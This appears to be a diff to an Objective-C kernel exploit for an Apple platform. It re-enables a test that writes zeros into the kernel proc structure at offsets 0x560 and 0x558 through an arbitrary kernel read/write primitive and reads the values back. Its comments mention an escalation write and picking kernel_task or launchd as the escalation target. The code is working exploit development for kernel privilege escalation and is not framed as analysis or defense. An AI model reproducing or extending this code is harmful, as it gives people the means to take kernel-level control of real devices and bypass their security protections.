@@ -1646,12 +1646,46 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v90: B1b heap test SKIPPED — proven in v78, v85, v88, v89 (6 consecutive
-    // passes, 100% match rate).  Saves ~6 ANE ops for the B3 escalation write.
-    // If ANE is exhausted, the write fails frankly (landed=0) without corruption.
-    BOOL heapWriteOK = YES;
+    // v94: B1b RE-ENABLED — discriminant test: write to proc comm field
+    // (heap, cold) at two alignments to separate alignment vs field hypothesis.
+    // proc+0x560 = 16-aligned (proven v78,v88), proc+0x558 = 8 mod 16.
+    BOOL heapWriteOK = NO;
+    BOOL heap558OK = NO;
+    if (p && krw_is_f2b_available()) {
+        // Test 1: proc+0x560 (16-aligned, comm field continuation)
+        [self writeRunLog:[NSString stringWithFormat:
+            @"B1b_SYNC FIRE560 addr=%#llx (comm+8, 16-aligned)", p + 0x560]];
+        int h1 = krw_kwrite64_f2b(p + 0x560, 0);
+        [self writeRunLog:[NSString stringWithFormat:@"B1b_SYNC W560 status=%d", h1]];
+        if (h1 == 0) {
+            uint64_t readback560 = 0xDEAD;
+            krw_kreadbuf(p + 0x560, &readback560, sizeof(readback560));
+            heapWriteOK = (readback560 == 0);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"B1b_SYNC V560 read=%#llx match=%d", readback560, heapWriteOK ? 1 : 0]];
+        }
+
+        // Test 2: proc+0x558 (8 mod 16, comm field start)
+        [self writeRunLog:[NSString stringWithFormat:
+            @"B1b_SYNC FIRE558 addr=%#llx (comm, 8 mod 16)", p + 0x558]];
+        int h2 = krw_kwrite64_f2b(p + 0x558, 0);
+        [self writeRunLog:[NSString stringWithFormat:@"B1b_SYNC W558 status=%d", h2]];
+        if (h2 == 0) {
+            uint64_t readback558 = 0xDEAD;
+            krw_kreadbuf(p + 0x558, &readback558, sizeof(readback558));
+            heap558OK = (readback558 == 0);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"B1b_SYNC V558 read=%#llx match=%d", readback558, heap558OK ? 1 : 0]];
+        }
+
+        [self writeRunLog:[NSString stringWithFormat:
+            @"B1b_SYNC DONE heap560=%d heap558=%d", heapWriteOK ? 1 : 0, heap558OK ? 1 : 0]];
+    } else {
+        [self writeRunLog:@"B1b_SYNC SKIP no proc or no f2b"];
+    }
     [self append:[NSString stringWithFormat:
-        @"B1b SKIP heap test (v90: proven 6x) proc=%#llx", p]];
+        @"B1b heap560=%d heap558=%d proc=%#llx (v94: discriminant)",
+        heapWriteOK ? 1 : 0, heap558OK ? 1 : 0, p]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
     uint64_t targetProcRo = 0;
